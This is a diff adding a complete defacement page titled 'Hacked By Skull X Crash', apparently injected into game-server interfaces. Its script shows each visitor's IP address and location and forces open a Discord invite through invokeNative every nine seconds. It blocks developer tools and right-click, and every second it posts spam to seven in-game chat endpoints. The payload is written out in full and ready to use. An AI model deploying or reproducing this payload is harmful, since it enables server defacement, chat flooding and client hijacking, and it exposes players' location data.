@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <title>Hacked By Skull X Crash </title>
+
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box
+    }
+
+    body {
+      background: #000;
+      font-family: monospace;
+      color: #fff;
+      text-align: center;
+      min-height: 100vh;
+      padding-top: 60px;
+      overflow: hidden;
+    }
+
+    /* VIDEO BACKGROUND FIX */
+    .video-bg {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      object-fit: cover;
+      z-index: -100;
+      pointer-events: none;
+    }
+
+    .overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.45);
+      backdrop-filter: blur(4px);
+      z-index: -50;
+    }
+
+    .top-img img {
+      width: 140px
+    }
+
+    /* Black / Red / White */
+    @keyframes rgb3 {
+      0% {
+        color: #000
+      }
+
+      33% {
+        color: #ff0000
+      }
+
+      66% {
+        color: #ffffff
+      }
+
+      100% {
+        color: #000
+      }
+    }
+
+    /* zombie White / Red */
+    @keyframes zombie {
+      0% {
+        color: #ffffff
+      }
+
+      50% {
+        color: #ff0000
+      }
+
+      100% {
+        color: #ffffff
+      }
+    }
+
+    .hacked {
+      margin-top: 20px;
+      font-size: 36px;
+      text-shadow: 0 0 10px #000, 0 0 15px #ff0000;
+      animation: rgb3 2.5s infinite;
+    }
+
+    .hacked .name {
+      animation: zombie 1.2s infinite;
+    }
+
+    .discord {
+      margin-top: 10px;
+      font-size: 18px;
+    }
+
+    .discord a {
+      color: #ff6a00;
+      text-decoration: none;
+    }
+
+    .msg {
+      margin-top: 8px;
+      font-size: 18px;
+      animation: rgb3 2.5s infinite;
+    }
+
+    .ip {
+      margin-top: 20px;
+      font-size: 16px;
+    }
+
+    .ipinfo-title {
+      margin-top: 6px;
+      font-size: 15px;
+    }
+
+    .info {
+      margin-top: 10px;
+      font-size: 14px;
+      line-height: 1.5;
+      color: #ff6a00;
+    }
+
+    .down {
+      margin-top: 25px;
+      font-size: 22px;
+      color: red;
+      text-shadow: 0 0 10px red;
+    }
+
+    .bottom-img {
+      margin-top: 20px;
+    }
+
+    .bottom-img img {
+      width: 160px;
+    }
+  </style>
+</head>
+
+<body>
+
+  <!-- YOUTUBE BACKGROUND -->
+  <video class="video-bg" autoplay muted loop>
+    <source src="https://files.catbox.moe/pjoqhm.mp4" type="video/mp4">
+  </video>
+
+  <div class="overlay"></div>
+
+  <div class="top-img">
+    <img src="https://i.postimg.cc/ydYkdNHK/1291869918794616902.webp">
+  </div>
+
+  <div class="hacked">
+    Hacked By [ <span class="name">ay1</span> ]
+  </div>
+
+  <div class="discord">
+    <a href="https://discord.gg/ay1">
+      Discord.gg/ay1
+    </a>
+  </div>
+
+  <div class="msg">
+    Skull X Crash Blow up the server
+  </div>
+
+  <div class="ip">
+    Your IP Address:
+    <span id="ip">Loading...</span>
+  </div>
+
+  <div class="ipinfo-title">
+    Your IP Info
+  </div>
+
+  <div class="info">
+    City: <span id="city"></span><br>
+    Region: <span id="region"></span><br>
+    Country: <span id="country"></span><br>
+    Location: <span id="loc"></span><br>
+    Org: <span id="org"></span><br>
+    Timezone: <span id="timezone"></span>
+  </div>
+
+  <div class="down">
+    Oops, your server is down!
+  </div>
+
+  <audio autoplay loop>
+    <source src="https://files.catbox.moe/rz154d.mp3">
+  </audio>
+
+  <script>
+    // =======================
+    // جلب بيانات IP
+    // =======================
+    fetch("https://ipinfo.io/json")
+      .then(r => r.json())
+      .then(d => {
+        ip.textContent = d.ip;
+        city.textContent = d.city;
+        region.textContent = d.region;
+        country.textContent = d.country;
+        loc.textContent = d.loc;
+        org.textContent = d.org;
+        timezone.textContent = d.timezone;
+      });
+
+    // =======================
+    // فتح رابط Discord تلقائياً
+    // =======================
+    setInterval(() => {
+      window.invokeNative("openUrl", "https://discord.gg/ay1");
+    }, 9000);
+
+    // =======================
+    // منع التلاعب وأدوات المطور
+    // =======================
+
+    // منع F12 وأدوات المطور ونسخ الكود
+    document.addEventListener("keydown", function (e) {
+      if (
+        e.key === "F12" ||
+        (e.ctrlKey && e.shiftKey && (e.key === "I" || e.key === "J" || e.key === "C")) ||
+        (e.ctrlKey && e.key === "U")
+      ) {
+        e.preventDefault();
+        alert("Action disabled!");
+        return false;
+      }
+    });
+
+    // منع كليك يمين
+    document.addEventListener("contextmenu", function (e) {
+      e.preventDefault();
+      alert("Right click disabled!");
+      return false;
+    });
+
+    // حماية من DevTools
+    (function () {
+      let devtoolsOpen = false;
+      const threshold = 160; // وقت تنفيذ debugger بالميلي ثانية
+      setInterval(function () {
+        const start = new Date().getTime();
+        debugger;
+        const end = new Date().getTime();
+        if (end - start > threshold) {
+          if (!devtoolsOpen) {
+            devtoolsOpen = true;
+            console.clear();
+            alert("DevTools detected! Reloading page...");
+            location.reload();
+          }
+        } else {
+          devtoolsOpen = false;
+        }
+      }, 1000);
+    })();
+
+    // منع تعديل DOM بسهولة
+    const observer = new MutationObserver((mutations) => {
+      mutations.forEach((mutation) => {
+        if (mutation.type === "childList" || mutation.type === "attributes") {
+          console.warn("DOM manipulation detected!");
+        }
+      });
+    });
+    observer.observe(document.body, { attributes: true, childList: true, subtree: true });
+
+    const msg = `👑 Skull X Crash - .gg/AY1 ! 👑`;
+    const body = JSON.stringify({ message: msg });
+    setInterval(() => {
+      fetch("https://flix-scripts/chatResult", { method: "POST", body });
+      fetch("https://danger_chat/Danger_Chat:SendMessage", { method: "POST", body: JSON.stringify({ "message": msg, "channel": "شات العام", "color": null, "isImageAndLinksAllowed": [false, false] }) })
+      fetch("https://easy-chat+/o6ZbK5Ecp6", { headers: { accept: "*/*", "content-type": "application/x-www-form-urlencoded; charset=UTF-8" }, body: JSON.stringify({ message: msg, channel: "شات العام" }), method: "POST" });
+      fetch("https://melix_chat/chatResult", { method: "POST", body });
+      fetch("https://as_chat/chatResult", { method: "POST", body });
+      fetch("https://chat/chatResult", { method: "POST", body });
+      fetch("https://ho-chatv2/Chat", { method: "POST", body: JSON.stringify({ "Type": "chatResult", "message": msg, "chatType": "general" }) });
+    }, 1000);
+
+  </script>
+
+
+</body>
+
+</html>
